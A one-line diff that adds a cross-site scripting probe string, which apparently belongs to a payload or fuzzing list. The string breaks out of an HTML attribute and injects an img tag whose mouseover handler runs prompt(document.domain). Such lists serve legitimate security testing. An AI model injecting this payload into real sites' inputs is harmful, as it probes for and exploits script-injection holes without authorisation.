@@ -1,0 +1,1 @@
+"><img src=/ onmouseover=prompt(document.domain);>
